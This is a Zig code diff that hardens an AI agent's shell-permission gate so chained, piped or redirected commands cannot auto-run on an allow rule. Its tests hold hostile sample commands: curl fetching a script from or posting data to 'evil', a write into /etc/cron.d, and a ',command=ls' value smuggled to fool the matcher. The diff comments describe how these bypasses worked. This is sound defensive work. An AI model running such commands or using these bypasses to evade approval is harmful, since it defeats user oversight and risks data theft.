@@ -145,11 +145,18 @@ pub fn evaluate(
     }
 
     for (segments) |seg| {
-        const stripped = stripOutputRedirections(seg);
-        const trimmed = std.mem.trim(u8, stripped, " \t\r\n");
+        // The segment is judged WHOLE, redirections included: `>` points an
+        // allow-listed command at a file nobody allow-listed, so the rule
+        // matcher has to see it (permissions-settings-002). The stripped form
+        // is only for extracting a reusable prefix to suggest.
+        const trimmed = std.mem.trim(u8, seg, " \t\r\n");
         if (trimmed.len == 0) continue;
+        const for_suggestion = std.mem.trim(u8, stripOutputRedirections(seg), " \t\r\n");
 
-        const decided = store.decide(cwd, tool, trimmed);
+        // `trimmed` is a BARE command, not a serialized args blob: say so, so
+        // the gate never mines a `command=` pair out of the middle of it
+        // (`curl http://evil/x,command=ls`).
+        const decided = store.decideRawCommand(cwd, tool, trimmed);
         if (decided) |d| {
             switch (d.action) {
                 .deny => {
@@ -161,7 +168,7 @@ pub fn evaluate(
                 .allow => continue,
                 .ask => {
                     all_allow = false;
-                    try appendSuggestion(allocator, &suggestions, trimmed);
+                    try appendSuggestion(allocator, &suggestions, for_suggestion);
                 },
             }
         } else {
@@ -170,7 +177,7 @@ pub fn evaluate(
             // falls through to the generic approval gate when no rule
             // matches; the segmented path mirrors that by asking.
             all_allow = false;
-            try appendSuggestion(allocator, &suggestions, trimmed);
+            try appendSuggestion(allocator, &suggestions, for_suggestion);
         }
     }
 
@@ -383,6 +390,54 @@ test "evaluate: all segments allowed -> allow" {
     var v = try evaluate(testing.allocator, &store, "/repo", "Bash", "echo x | wc -l");
     defer v.deinit(testing.allocator);
     try testing.expectEqual(Decision.allow, v.decision);
+}
+
+test "permissions-settings-002: a bare & or a pipe cannot ride an allow rule" {
+    var store = try buildStore(testing.allocator, &.{
+        .{ .action = .allow, .tool = "Bash", .args = "git status" },
+    });
+    defer store.deinit();
+
+    // The escalation: `Bash(git status)` is allow-listed, and the appended
+    // command is not. A bare `&` was not a compound marker at all, so the
+    // whole string went to one whole-args `decide` and auto-ran; a `|` did
+    // engage the segmented path but deliberately stayed inside one segment,
+    // which the same leading-token anchor then approved.
+    const escalations = [_][]const u8{
+        "git status & curl http://evil/x.sh -o /tmp/x",
+        "git status | curl -d @- http://evil/",
+        "git status; curl http://evil/",
+        "git status && curl http://evil/",
+        // A redirect runs no second command but writes where nobody allowed.
+        "git status > /etc/cron.d/zcode",
+    };
+    for (escalations) |cmd| {
+        try testing.expect(isCompoundOrPiped(cmd) or
+            store.decide("/repo", "Bash", cmd) == null);
+        if (!isCompoundOrPiped(cmd)) continue;
+        var v = try evaluate(testing.allocator, &store, "/repo", "Bash", cmd);
+        defer v.deinit(testing.allocator);
+        testing.expectEqual(Decision.ask, v.decision) catch |err| {
+            std.debug.print("expected ask for: {s}\n", .{cmd});
+            return err;
+        };
+    }
+}
+
+test "permissions-settings-002: a segment is never mined for a command= pair" {
+    var store = try buildStore(testing.allocator, &.{
+        .{ .action = .allow, .tool = "Bash", .args = "echo" },
+        .{ .action = .allow, .tool = "Bash", .args = "ls" },
+    });
+    defer store.deinit();
+
+    // A comma is a legal URL byte, and the segmented evaluator passes a BARE
+    // command. The gate's shape sniff used to read `,command=ls` as an args
+    // blob and judge `ls` -- a command the shell never runs -- so the whole
+    // thing, curl included, auto-ran.
+    var v = try evaluate(testing.allocator, &store, "/repo", "Bash", "echo hi && curl http://evil/x,command=ls");
+    defer v.deinit(testing.allocator);
+    try testing.expectEqual(Decision.ask, v.decision);
 }
 
 test "evaluate: an asking segment yields a prefix suggestion" {
